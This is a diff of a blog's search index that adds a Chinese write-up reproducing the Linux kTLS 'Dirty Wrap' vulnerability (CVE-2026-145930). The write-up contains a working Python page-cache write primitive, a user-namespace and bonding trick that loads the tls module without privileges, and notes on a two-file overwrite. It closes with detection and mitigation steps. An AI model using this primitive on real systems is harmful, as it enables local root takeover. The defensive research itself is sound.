@@ -32,6 +32,141 @@
       </tags>
   </entry>
   <entry>
+    <title>Dirty Wrap（CVE-2026-145930）复现：16 字节 gap、4051 字节的 4K 墙与 page-cache 写原语</title>
+    <url>/2026/12/23/dirty-wrap-cve-2026-145930-ktls-pagecache-4051/</url>
+    <content><![CDATA[<h2 id="起因34-字节的-su和一个被一句话带过的-16-字节"><a class="anchor" href="#起因34-字节的-su和一个被一句话带过的-16-字节">#</a> 起因：34 字节的 su，和一个被一句话带过的 16 字节</h2>
+<p>2026-12-16，Juan Agustin Niccolini 在 oss-security 发了 CVE-2026-145930（Dirty Wrap）：kTLS 里  <code>sg.curr</code>  这个复制游标没人负责。 <code>splice()</code>  之后再来一个  <code>send()</code> ，复制循环会绕  <code>sk_msg</code>  环一圈，把数据写进环首那个「只读文件的 page cache 页」。公开利用把  <code>su</code>  入口点的 34 字节换成 shellcode；影响范围从 4.20（2018-12-23， <code>d829e9c4112b</code> ）到 7.4-rc6 的修复  <code>80a141905909</code> ，6.1.195 / 6.6.165 / 6.12.122 / 6.18.68 / 7.3.9 都拿到了回移。</p>
+<a id="more"></a>
+<p>我按着补丁和引入 commit，在自建靶场把这东西重写了一遍，想量清楚三件事：16 字节 gap 的边界条件到底长什么样（不是「15、17 不中」就算完）、一条 record 最多能往 page cache 里写多少、跨页和跨文件行不行。环境 Debian 13、 <code>6.12.115+deb13.1-amd64</code> 、 <code>CONFIG_TLS=m</code> ；靶子是自己建的 root:root 0444 测试文件，全程 O_RDONLY，<strong>没碰 /bin/su</strong>。</p>
+<h2 id="11-行补丁和游标三不管"><a class="anchor" href="#11-行补丁和游标三不管">#</a> 11 行补丁和「游标三不管」</h2>
+<p>修复本身只有 11 行，全在  <code>tls_clone_plaintext_msg()</code> ：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/net/tls/tls_sw.c</span></span><br><span class="line"><span class="comment">+++ b/net/tls/tls_sw.c</span></span><br><span class="line">@@ -349,6 +349,17 @@ static int tls_clone_plaintext_msg(struct sock *sk, int required)</span><br><span class="line"> 	 */</span><br><span class="line"> 	skip = prot-&gt;prepend_size + msg_pl-&gt;sg.size;</span><br><span class="line"></span><br><span class="line"><span class="addition">+	if (msg_pl-&gt;sg.size) &#123;</span></span><br><span class="line"><span class="addition">+		u32 i = msg_pl-&gt;sg.end;</span></span><br><span class="line"><span class="addition">+</span></span><br><span class="line"><span class="addition">+		sk_msg_iter_var_prev(i);</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.curr = i;</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.copybreak = msg_pl-&gt;sg.data[i].length;</span></span><br><span class="line"><span class="addition">+	&#125; else &#123;</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.curr = msg_pl-&gt;sg.start;</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.copybreak = 0;</span></span><br><span class="line"><span class="addition">+	&#125;</span></span><br><span class="line"><span class="addition">+</span></span><br><span class="line"> 	return sk_msg_clone(sk, msg_pl, msg_en, skip, len);</span><br><span class="line"> &#125;</span><br></pre></td></tr></table></figure>
+<p>把另外两段代码摆在一起就懂了：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* net/tls/tls_sw.c, tls_sw_sendmsg_splice() —— 2023 年 CVE-2024-0646 的修复 */</span></span><br><span class="line">sk_msg_page_add(msg_pl, page, part, off);</span><br><span class="line">msg_pl-&gt;sg.copybreak = <span class="number">0</span>;</span><br><span class="line">msg_pl-&gt;sg.curr = msg_pl-&gt;sg.end;      <span class="comment">/* splice 之后把游标指到第一个空闲槽 */</span></span><br><span class="line"></span><br><span class="line"><span class="comment">/* net/core/skmsg.c, sk_msg_clone() —— 2019 年加的合并捷径 */</span></span><br><span class="line"><span class="keyword">if</span> (sg_page(sge) == sg_page(sgd) &amp;&amp;</span><br><span class="line">    sg_virt(sge) + off == sg_virt(sgd) + sgd-&gt;length) &#123;</span><br><span class="line">        sgd-&gt;length += sge_len;        <span class="comment">/* 只比地址，不占新槽，end 不动 */</span></span><br><span class="line">        dst-&gt;sg.size += sge_len;</span><br><span class="line">&#125; <span class="keyword">else</span> <span class="keyword">if</span> (!sk_msg_full(dst)) &#123;</span><br><span class="line">        sk_msg_page_add(dst, sg_page(sge), sge_len, sge_off);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">/* net/core/skmsg.c, sk_msg_memcopy_from_iter() */</span></span><br><span class="line"><span class="keyword">int</span> i = msg-&gt;sg.curr;</span><br><span class="line"><span class="keyword">do</span> &#123;</span><br><span class="line">        sge = sk_msg_elem(msg, i);</span><br><span class="line">        <span class="keyword">if</span> (msg-&gt;sg.copybreak &gt;= sge-&gt;length) &#123;</span><br><span class="line">                msg-&gt;sg.copybreak = <span class="number">0</span>;</span><br><span class="line">                sk_msg_iter_var_next(i);</span><br><span class="line">                <span class="keyword">if</span> (i == msg-&gt;sg.end)</span><br><span class="line">                        <span class="keyword">break</span>;          <span class="comment">/* 判等写在 next 之后 */</span></span><br><span class="line">                ...</span><br><span class="line">&#125; <span class="keyword">while</span> (i != msg-&gt;sg.end);</span><br></pre></td></tr></table></figure>
+<p><code>splice</code>  把  <code>curr</code>  放在  <code>end</code> ，指望下一个  <code>send()</code>  会占那个槽； <code>sk_msg_clone()</code>  一旦走了合并捷径， <code>end</code>  不动， <code>curr</code>  就停在空槽上。 <code>sk_msg_memcopy_from_iter()</code>  从  <code>curr</code>  起步，碰到空槽（length=0）走  <code>next(i)</code> ，<strong>先自增、再判  <code>== end</code> </strong>，刚好越过终点，沿着一串空槽绕回  <code>sg.start</code> —— 也就是环首那个刚  <code>splice</code>  进来的文件页。</p>
+<p>时间线摊平：</p>
+<table>
+<thead>
+<tr>
+<th>commit</th>
+<th>版本</th>
+<th>做了什么</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>d829e9c4112b</code></td>
+<td>4.20 (2018)</td>
+<td>kTLS 迁到通用  <code>sk_msg</code> ，splice 路径不碰  <code>curr</code></td>
+</tr>
+<tr>
+<td><code>fda497e5f5b8</code></td>
+<td>5.1 (2019)</td>
+<td><code>sk_msg_clone()</code>  加「末尾地址连续就合并」的捷径</td>
+</tr>
+<tr>
+<td><code>c5a595000e26</code></td>
+<td>6.7 (2023)</td>
+<td>CVE-2024-0646 修复：splice 后  <code>curr = end</code> 、 <code>copybreak = 0</code></td>
+</tr>
+<tr>
+<td><code>80a141905909</code></td>
+<td>7.4-rc6</td>
+<td>拷贝前由  <code>tls_clone_plaintext_msg()</code>  自己设好  <code>curr</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="靶场第一步谁能把-tls-模块拉起来"><a class="anchor" href="#靶场第一步谁能把-tls-模块拉起来">#</a> 靶场第一步：谁能把 tls 模块拉起来</h2>
+<p>本机  <code>CONFIG_TLS=m</code> ，开机  <code>lsmod</code>  里没有 tls。用 nobody（uid 65534）跑原语，第一步就卡住：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups python3 -c &quot;import socket;s=socket.socket();s.bind((&#x27;127.0.0.1&#x27;,0));s.connect(s.getsockname());s.setsockopt(6,31,b&#x27;tls&#x27;)&quot;</span><br><span class="line">FileNotFoundError: [Errno 2] No such file or directory</span><br></pre></td></tr></table></figure>
+<p><code>setsockopt(TCP_ULP, &quot;tls&quot;)</code>  直接 ENOENT。翻  <code>net/ipv4/tcp_ulp.c</code>  第 42 行：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (!ulp &amp;&amp; capable(CAP_NET_ADMIN)) &#123;</span><br><span class="line">	request_module(<span class="string">&quot;tcp-ulp-%s&quot;</span>, name);</span><br></pre></td></tr></table></figure>
+<p>这个自动加载口子要  <code>CAP_NET_ADMIN</code> ，普通用户戳不动。那作者为什么还能靠它打容器？因为有些发行版系统自己会把 tls 加载好（他的表里 Ubuntu 22.04/24.04、SLES 16.1 在 AWS 上会）。Debian 13 默认没有 —— 还能不能拉起来？能，走用户命名空间 + bonding：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">    unshare -Urn sh -c &#x27;ip link add dwbond0 type bond&#x27;; echo rc=$?</span><br><span class="line">rc=0</span><br><span class="line">$ lsmod | grep -wE &#x27;bonding|tls&#x27;</span><br><span class="line">bonding               270336  0</span><br><span class="line">tls                   155648  1 bonding</span><br></pre></td></tr></table></figure>
+<p><code>bonding</code>  依赖  <code>tls</code> ，内核替 nobody 把模块装上了。这也解释了为什么  <code>blacklist tls</code>  不管用：blacklist 挡不住依赖拉取，得用  <code>install tls /bin/false</code> 。</p>
+<div class="note info">
+<p>别用「unprivileged_userns_clone 关没关」来判断一台机器能不能打。Debian 13 默认 lsmod 里确实没 tls，但  <code>unshare -Urn</code>  +  <code>ip link add ... type bond</code>  就能把它拉进来（这里实测 nobody、rc=0）。</p>
+</div>
+<h2 id="原语本体"><a class="anchor" href="#原语本体">#</a> 原语本体</h2>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="comment">#dw_probe.py — 最小 page-cache 写原语，只对自建 root 0444 测试文件动手</span></span><br><span class="line"><span class="keyword">import</span> os, socket, struct</span><br><span class="line"></span><br><span class="line">SOL_TCP, TCP_ULP = <span class="number">6</span>, <span class="number">31</span></span><br><span class="line">SOL_TLS, TLS_TX = <span class="number">282</span>, <span class="number">1</span></span><br><span class="line">MSG_MORE, SPLICE_F_MORE = <span class="number">0x8000</span>, <span class="number">4</span></span><br><span class="line">CRYPTO = struct.pack(<span class="string">&quot;&lt;HH&quot;</span>, <span class="number">0x0303</span>, <span class="number">51</span>) + bytes(<span class="number">36</span>)   <span class="comment"># TLS1.2 + AES-GCM-128，key 留 0</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">tls_sock</span>():</span></span><br><span class="line">    s = socket.socket()</span><br><span class="line">    s.bind((<span class="string">&quot;127.0.0.1&quot;</span>, <span class="number">0</span>)); s.connect(s.getsockname())</span><br><span class="line">    s.setsockopt(SOL_TCP, TCP_ULP, <span class="string">b&quot;tls&quot;</span>)</span><br><span class="line">    s.setsockopt(SOL_TLS, TLS_TX, CRYPTO)</span><br><span class="line">    <span class="keyword">return</span> s</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">record</span>(<span class="params">s, fd, off, n, gap, payload</span>):</span></span><br><span class="line">    pr, pw = os.pipe()</span><br><span class="line">    os.lseek(fd, off, <span class="number">0</span>)</span><br><span class="line">    os.splice(fd, pw, n, <span class="literal">None</span>, <span class="literal">None</span>, <span class="number">0</span>)                       <span class="comment"># 1) 文件页 -&gt; pipe</span></span><br><span class="line">    os.splice(pr, s.fileno(), n, <span class="literal">None</span>, <span class="literal">None</span>, SPLICE_F_MORE)   <span class="comment">#    pipe -&gt; 悬着的 record</span></span><br><span class="line">    a, b = socket.socketpair(socket.AF_UNIX, socket.SOCK_STREAM)</span><br><span class="line">    a.sendall(<span class="string">b&quot;C&quot;</span> * gap)                                     <span class="comment"># 2) 16 B 走一遍 AF_UNIX</span></span><br><span class="line">    os.splice(b.fileno(), pw, gap, <span class="literal">None</span>, <span class="literal">None</span>, <span class="number">0</span>)</span><br><span class="line">    os.splice(pr, s.fileno(), gap, <span class="literal">None</span>, <span class="literal">None</span>, SPLICE_F_MORE) <span class="comment">#    再 splice 进同一 record</span></span><br><span class="line">    s.send(payload, MSG_MORE)                                 <span class="comment"># 3) clone 合并 -&gt; copy 回绕</span></span><br><span class="line">    s.send(<span class="string">b&quot;Z&quot;</span>)                                              <span class="comment"># 4) 收掉 record</span></span><br><span class="line">    os.close(pr); os.close(pw); a.close(); b.close()</span><br><span class="line"></span><br><span class="line">fd = os.open(<span class="string">&quot;/var/tmp/dwlab/target.bin&quot;</span>, os.O_RDONLY)</span><br><span class="line">s = tls_sock()</span><br><span class="line">record(s, fd, <span class="number">0</span>, <span class="number">34</span>, <span class="number">16</span>, bytes(range(<span class="number">34</span>)))</span><br><span class="line">s.close()</span><br><span class="line">print(os.pread(fd, <span class="number">34</span>, <span class="number">0</span>) == bytes(range(<span class="number">34</span>)))                <span class="comment"># True</span></span><br></pre></td></tr></table></figure>
+<p>跑出来是  <code>True</code> ：文件前 34 字节变成  <code>00 01 02 ... 21</code> ， <code>stat</code>  的 mtime 连纳秒都没变。这一步和公开 PoC 一样，接下来才是量尺寸。</p>
+<h2 id="gap-为什么偏偏是-16"><a class="anchor" href="#gap-为什么偏偏是-16">#</a> gap 为什么偏偏是 16</h2>
+<p>拿 n=34 扫了 k ∈ {0,1,2,4,8,12,14,15,16,17,18,20,24,31,32,33,48} 共 17 个值，每跑一个都先清缓存把文件还原，只有 k=16 命中，其余全是 0 字节：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">k=0/1/2/4/8     changed=False</span><br><span class="line">k=12/14/15      changed=False</span><br><span class="line">k=16            changed=True   34/34 字节</span><br><span class="line">k=17/18/20/24   changed=False</span><br><span class="line">k=31/32/33/48   changed=False</span><br></pre></td></tr></table></figure>
+<p>原因在  <code>task_frag</code>  的排布。kTLS 的加密缓冲  <code>msg_en</code>  来自  <code>sk_msg_alloc()</code>  →  <code>sk_page_frag(sk)</code>  →  <code>current-&gt;task_frag</code> ，是本线程一块 32 KB order-3 compound page（ <code>SKB_FRAG_PAGE_ORDER = get_order(32768)</code> ）。AF_UNIX socket 里那 16 字节， <code>splice()</code>  出来时走  <code>skb_splice_bits()</code>  →  <code>spd_fill_page(linear=true)</code>  →  <code>linear_to_page()</code> ，它把 skb 的线性数据 <strong>memcpy 进同一个  <code>sk_page_frag</code> </strong>。所以三块东西按分配顺序紧挨着：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">offset 0      msg_en chunk1 = 13 + n + 16      n=34 时 [0, 63)</span><br><span class="line">offset 63     linear_to_page() 抄来的 16 B gap        [63, 79)</span><br><span class="line">offset 79     msg_en chunk2（gap 的密文位）16 B        [79, 95)</span><br><span class="line">offset 95     msg_en chunk3（payload 的密文位）34 B    [95, 129)</span><br></pre></td></tr></table></figure>
+<p><code>tls_clone_plaintext_msg()</code>  里  <code>skip = prepend(13) + n + k</code> ，要在  <code>msg_en</code>  的 scatterlist 里走那么远，正好落到 chunk2 的头上（ <code>sg_virt(sge) == slot1 末尾</code> ）才有合并。chunk1 长度是  <code>13 + n + 16</code> ，所以  <code>skip</code>  得等于它 →  <code>k = 16</code> ，正好是 AES-GCM 的 tag 长度。k 小 1 时 skip 落在 chunk1 最后一字节（ <code>sge-&gt;length &gt; off</code>  就 break 了），k 大 1 时越过 chunk2 头一个字节 —— 都合不上。</p>
+<div class="note warning">
+<p>16 不是「16 字节对齐」，是  <code>prot-&gt;tag_size</code> 。ChaCha20-Poly1305 的 tag 也是 16，数字恰好一样；换成 tag 8 的套件就得重算。</p>
+</div>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059083296-nygb0-dw_layout_2hao.png" alt="task_frag 布局与 sk_msg 环" /></p>
+<h2 id="4051一条-record-的-4k-墙"><a class="anchor" href="#4051一条-record-的-4k-墙">#</a> 4051：一条 record 的 4K 墙</h2>
+<p>把 n 开大，一条 record 能写多少？一开大就发现不对：n=4096 直接失败，n=4050 却成功。逐格逼近：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">n=4050  changed=True   contig=4050</span><br><span class="line">n=4051  changed=True   contig=4051</span><br><span class="line">n=4052  changed=False  contig=0</span><br><span class="line">...     一直试到 4061 全 False</span><br><span class="line">n=4096 / 8184 / 8185 / 12288   changed=False</span><br></pre></td></tr></table></figure>
+<p>分界线  <code>4051 = 4096 - 13 - 16 - 16</code> ，也就是  <code>n + prepend + tag + gap &lt;= PAGE_SIZE</code> 。到 4052，16 字节 gap 就跨过了第一个 4K 子页边界。卡的地方不在  <code>sk_msg_clone</code> ，在取 pipe 页的  <code>iov_iter_extract_bvec_pages()</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* lib/iov_iter.c */</span></span><br><span class="line">skip  += i-&gt;bvec-&gt;bv_offset;</span><br><span class="line">page   = i-&gt;bvec-&gt;bv_page + skip / PAGE_SIZE;   <span class="comment">/* 跨页 -&gt; 变成 compound 子页 */</span></span><br><span class="line">offset  = skip % PAGE_SIZE;</span><br><span class="line">...</span><br><span class="line">size = <span class="keyword">min_t</span>(<span class="keyword">size_t</span>, size, maxpages * PAGE_SIZE - offset);  <span class="comment">/* 被截在 4K 边界 */</span></span><br></pre></td></tr></table></figure>
+<p>n=4052 时 gap 落在 task_frag 的  <code>[4081, 4097)</code> ：第一次提取只给 15 字节（ <code>page = head</code> ，offset 4081），第二次给 1 字节（ <code>page = head+1</code> ，offset 0）。 <code>tls_sw_sendmsg_splice()</code>  的循环于是往  <code>msg_pl</code>  里塞了<strong>两个</strong>槽：slot1 = 15 字节、slot2 = 1 字节， <code>end</code>  变 3。</p>
+<p>轮到  <code>send(payload)</code> ， <code>skip=4081</code>  落到 chunk2（ <code>sg_virt = head+4097</code> ）； <code>sk_msg_clone()</code>  拿它和  <code>end-1</code>  那个槽比： <code>sg_page(sge)</code>  是 compound <strong>首页</strong>， <code>sg_page(sgd)</code>  是  <code>head+1</code>  这个<strong>子页指针</strong>， <code>sg_page(sge) == sg_page(sgd)</code>  直接为假 → 不合并 → 开新槽 →  <code>end</code>  前进 →  <code>curr</code>  落在有内容的槽上 → 这 4052 字节写进  <code>msg_en</code>  自己的加密缓冲，文件一个字节没动。</p>
+<p>想写更多，得让 gap 落回 4K 以内。线程的  <code>task_frag.offset</code>  初始不是 0 的话，上限还得减去这个偏移（ <code>4096 - 13 - 16 - 16 - offset</code> ）；反过来，一条 record 收尾、socket 关闭后  <code>task_frag</code>  页引用回到 1，下次  <code>skb_page_frag_refill()</code>  里的  <code>page_ref_count(pfrag-&gt;page) == 1</code>  分支会把  <code>offset</code>  重置成 0，对齐条件原样成立 —— 这正是下面多条 record 能连上的原因。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059089120-a67ub-dw_scan_2hao.png" alt="gap 扫描与 n 扫描" /></p>
+<h2 id="把-4051-拼起来16204-字节-4-页外加一条-record-写两个文件"><a class="anchor" href="#把-4051-拼起来16204-字节-4-页外加一条-record-写两个文件">#</a> 把 4051 拼起来：16204 字节 / 4 页，外加一条 record 写两个文件</h2>
+<p>同一个进程里连开 4 条 record，每条 4051 字节，覆写 0→4051、4051→8102、8102→12153、12153→16204：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups python3 dw_multi.py 16204</span><br><span class="line">&#123;&quot;total&quot;: 16204, &quot;matched&quot;: true, &quot;first_mismatch&quot;: null&#125;</span><br></pre></td></tr></table></figure>
+<p>16204 字节逐字节与 payload 相等，跨过 4 个 page-cache 页（0..4096..8192..12288..16384）。4 条全中反过来也验证了  <code>task_frag</code>  偏移确实在每条 record 收尾后回到了 0。</p>
+<p>更难看一点的用法：<strong>一条 record 的 slot 0 和 slot 1 可以是两个不同文件的页</strong>。先  <code>splice(a.bin 的 2000 B)</code> ，紧接着  <code>splice(b.bin 的 2000 B)</code> ，补 16 字节 gap，再  <code>send(4000 B)</code> ：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups python3 dw_twofile.py</span><br><span class="line">&#123;&quot;a_changed&quot;: true, &quot;a_match&quot;: true, &quot;b_changed&quot;: true, &quot;b_match&quot;: true&#125;</span><br></pre></td></tr></table></figure>
+<p>payload 前 2000 字节进了 a.bin、后 2000 字节进了 b.bin（合计仍受 4051 那条 4K 墙限制）。公开分析只写了「任意可读文件、任意偏移、任意字节」，没说同一条 record 能同时勾两个文件 —— 这对事后排查更难受：两个互不相干的只读文件同时出现内存篡改，中间没有任何写文件的 syscall。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059093802-rpqvv-dw_multi_2hao.png" alt="4 条 record 拼 16204 字节" /></p>
+<h2 id="盲区磁盘哈希不会变o_direct-对拍才看得见"><a class="anchor" href="#盲区磁盘哈希不会变o_direct-对拍才看得见">#</a> 盲区：磁盘哈希不会变，O_DIRECT 对拍才看得见</h2>
+<p>这是整件事最让人后背发凉的地方：页被  <code>copy_from_iter()</code>  直接改了内存，<strong>dirty 位一直没置</strong>，没有回写、没有 fsync 痕迹，mtime /ctime/size /mode 全部原样。覆写 4051 字节后做的对拍：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ dd if=target.bin bs=4096 count=1 2&gt;/dev/null | sha256sum</span><br><span class="line">11d4eac1b73c4977…  -</span><br><span class="line">$ dd if=target.bin iflag=direct bs=4096 count=1 2&gt;/dev/null | sha256sum</span><br><span class="line">6896d9ea3f73a443…  -        &lt;- 磁盘上原样</span><br><span class="line">$ stat -c &#x27;mtime=%y size=%s mode=%a&#x27; target.bin</span><br><span class="line">mtime=2026-12-24 04:20:43.017549680 +0800 size=16384 mode=444</span><br><span class="line">$ python3 -c &quot;import os;fd=os.open(&#x27;target.bin&#x27;,os.O_RDONLY);os.posix_fadvise(fd,0,0,os.POSIX_FADV_DONTNEED)&quot;</span><br><span class="line">$ sha256sum target.bin | cut -c1-16</span><br><span class="line">485db7a926943cd8            &lt;- 掉页后从磁盘重读，原样</span><br></pre></td></tr></table></figure>
+<p><code>dd ... iflag=direct</code>  绕 page cache 读出来和 buffered 读不一样，就是内存被改的直接证据。 <code>sha256sum</code> 、包校验这类走 page cache 的工具看到的是同一份被改过的页，帮不上忙。运行时信号只剩两条：</p>
+<ol>
+<li>auditd 的 syscall 序列： <code>setsockopt</code>  的  <code>a1=0x11a</code> （282 = SOL_TLS）+ 两次  <code>splice</code>  + 一次  <code>send</code> ，auid ≥ 1000、60 秒内 —— 公开检测规则走的就是这个；</li>
+<li><code>/proc/net/tls_stat</code>  的  <code>TlsTxSw</code>  计数。我实验结束时读到  <code>TlsTxSw 68</code> 、 <code>TlsCurrTxSw 0</code> —— 只能当弱信号，正经用 kTLS 的服务（nginx/HAProxy 之类）也会涨。</li>
+</ol>
+<div class="note danger">
+<p><code>echo 3 &gt; /proc/sys/vm/drop_caches</code>  或重启会把被改的页冲掉，文件「恢复原样」。已上线的机器要<strong>先取证再清缓存</strong>：先对拍、先看 auditd、先把可疑的 setuid / 共享库哈希和包里的值对一遍。</p>
+</div>
+<h2 id="处置顺序对着-12-17-起共享主机上的-exploit-文件"><a class="anchor" href="#处置顺序对着-12-17-起共享主机上的-exploit-文件">#</a> 处置顺序：对着 12-17 起共享主机上的 exploit 文件</h2>
+<p>公开利用出来后，CloudLinux / Imunify 在 12 月 17 日 12:25 UTC 起陆续在共享主机（CageFS 里）发现公开 exploit 文件落地，当时没确认打成功、也不在 CISA KEV；12 月 22 日 Ars 的稿子里 Niccolini 说知道一台 CloudLinux 9 疑似中招。该急的是共享主机、CI runner、容器宿主 ——「先有本地代码执行」是前提，但今天这个前提常常白送。</p>
+<p>我按这套顺序在本机走了一遍：</p>
+<ol>
+<li>先看 tls 在不在： <code>lsmod | grep -w tls</code> ；没在也把 userns → bond 这条路记上。</li>
+<li>未打补丁前先堵加载（实测有效）：</li>
+</ol>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;install tls /bin/false&#x27;</span> &gt; /etc/modprobe.d/block-tls-dirtywrap.conf</span><br><span class="line">modprobe -r bonding tls</span><br><span class="line">lsmod | grep -w tls || <span class="built_in">echo</span> <span class="string">&quot;tls gone&quot;</span></span><br><span class="line">modprobe tls        <span class="comment"># 预期报错</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">modprobe: ERROR: Error running install command &#x27;/bin/false&#x27; for module tls: retcode 1</span><br><span class="line">modprobe: ERROR: could not insert &#x27;tls&#x27;: Invalid argument</span><br></pre></td></tr></table></figure>
+<ol start="3">
+<li>升级内核：Debian trixie-security 已到  <code>6.12.122-1</code> （bookworm  <code>6.1.195-1</code> ），上游 7.4-rc6；这台  <code>apt-cache policy linux-image-amd64</code>  已经看到 Candidate  <code>6.12.122-1</code> ，装完等窗口重启后  <code>uname -r</code>  确认。</li>
+<li>清理： <code>echo 3 &gt; /proc/sys/vm/drop_caches</code>  把被改的页扔掉（只在取证之后做）。</li>
+<li>打上补丁核后删掉  <code>/etc/modprobe.d/block-tls-dirtywrap.conf</code> ；有 bond 接口的机器别在业务机上直接  <code>modprobe -r bonding</code> ，会拆 bond。</li>
+<li>凭据轮换：被改的是 page cache 里的内存文件，按 root 已失陷处理。</li>
+</ol>
+<p>这台机器的收尾：实验时加载过 tls → 结束立刻写  <code>install tls /bin/false</code>  →  <code>modprobe -r bonding tls</code>  →  <code>lsmod</code>  里无 tls →  <code>modprobe tls</code>  报  <code>Invalid argument</code>  → nobody 再试  <code>setsockopt(TCP_ULP, &quot;tls&quot;)</code>  回到 ENOENT。内核包等重启窗口再上。</p>
+<h2 id="参考"><a class="anchor" href="#参考">#</a> 参考</h2>
+<ul>
+<li>Juan Agustin Niccolini: Dirty Wrap: any user becomes root through kTLS — <span class="exturl" data-url="aHR0cHM6Ly9hZ3VzLnJlZC9EaXJ0eVdyYXA=">https://agus.red/DirtyWrap</span></li>
+<li>oss-security 通告 — <span class="exturl" data-url="aHR0cHM6Ly9vcGVud2FsbC5jb20vbGlzdHMvb3NzLXNlY3VyaXR5LzIwMjYvMTIvMTYvMw==">https://openwall.com/lists/oss-security/2026/12/16/3</span></li>
+<li>修复 commit  <code>80a141905909</code>  — <span class="exturl" data-url="aHR0cHM6Ly9naXQua2VybmVsLm9yZy9wdWIvc2NtL2xpbnV4L2tlcm5lbC9naXQvdG9ydmFsZHMvbGludXguZ2l0L2NvbW1pdC8/aWQ9ODBhMTQxOTA1OTA5YWUxZjQ2OTM4MTgwZTdmYjhjNzI5MTM2M2M5YQ==">https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=80a141905909ae1f46938180e7fb8c7291363c9a</span></li>
+<li>AlmaLinux: Dirty Wrap (CVE-2026-145930): Patched kernels — <span class="exturl" data-url="aHR0cHM6Ly9hbG1hbGludXgub3JnL2Jsb2cvMjAyNi0xMi0xNy1kaXJ0eXdyYXAtY3ZlLTIwMjYtMTQ1OTMwLw==">https://almalinux.org/blog/2026-12-17-dirtywrap-cve-2026-145930/</span></li>
+<li>Ahmed Memon: DirtyWrap CVE-2026-145930 PoC — <span class="exturl" data-url="aHR0cHM6Ly9haG1lZG1lbW9uLmlvL3Bvc3RzL2RpcnR5LXdyYXAtY3ZlLTIwMjYtMTQ1OTMw">https://ahmedmemon.io/posts/dirty-wrap-cve-2026-145930</span></li>
+<li>Debian Security Tracker — <span class="exturl" data-url="aHR0cHM6Ly9zZWN1cml0eS10cmFja2VyLmRlYmlhbi5vcmcvdHJhY2tlci9DVkUtMjAyNi0xNDU5MzA=">https://security-tracker.debian.org/tracker/CVE-2026-145930</span></li>
+<li>Ars Technica — <span class="exturl" data-url="aHR0cHM6Ly9hcnN0ZWNobmljYS5jb20vZ2FkZ2V0cy8yMDI2LzEyL2RpcnR5LXdyYXAtaXMtdGhlLWxhdGVzdC1pbi1hLXN0cmluZy1vZi1saW51eC1rZXJuZWwtdnVsbmVyYWJpbGl0aWVz">https://arstechnica.com/gadgets/2026/12/dirty-wrap-is-the-latest-in-a-string-of-linux-kernel-vulnerabilities</span></li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>CVE-2026-145930</tag>
+        <tag>Linux内核</tag>
+        <tag>kTLS</tag>
+        <tag>page-cache</tag>
+        <tag>漏洞分析</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>Forgejo CVE-2026-159194 端到端实测：describe 形态 base 绕过 fork 审批，四版本矩阵与原始数据</title>
     <url>/2026/12/24/forgejo-cve-2026-159194-describe-base-prt-secrets/</url>
     <content><![CDATA[<h2 id="开始"><a class="anchor" href="#开始">#</a> 开始</h2>
@@ -256,138 +391,109 @@
       </tags>
   </entry>
   <entry>
-    <title>Dirty Wrap（CVE-2026-145930）复现：16 字节 gap、4051 字节的 4K 墙与 page-cache 写原语</title>
-    <url>/2026/12/23/dirty-wrap-cve-2026-145930-ktls-pagecache-4051/</url>
-    <content><![CDATA[<h2 id="起因34-字节的-su和一个被一句话带过的-16-字节"><a class="anchor" href="#起因34-字节的-su和一个被一句话带过的-16-字节">#</a> 起因：34 字节的 su，和一个被一句话带过的 16 字节</h2>
-<p>2026-12-16，Juan Agustin Niccolini 在 oss-security 发了 CVE-2026-145930（Dirty Wrap）：kTLS 里  <code>sg.curr</code>  这个复制游标没人负责。 <code>splice()</code>  之后再来一个  <code>send()</code> ，复制循环会绕  <code>sk_msg</code>  环一圈，把数据写进环首那个「只读文件的 page cache 页」。公开利用把  <code>su</code>  入口点的 34 字节换成 shellcode；影响范围从 4.20（2018-12-23， <code>d829e9c4112b</code> ）到 7.4-rc6 的修复  <code>80a141905909</code> ，6.1.195 / 6.6.165 / 6.12.122 / 6.18.68 / 7.3.9 都拿到了回移。</p>
+    <title>同源不止 Forgejo：Gitea 28.5.0 的 pull_request_target 也能被 describe base 骗过</title>
+    <url>/2026/12/24/gitea-28-5-0-pull-request-target-describe-base/</url>
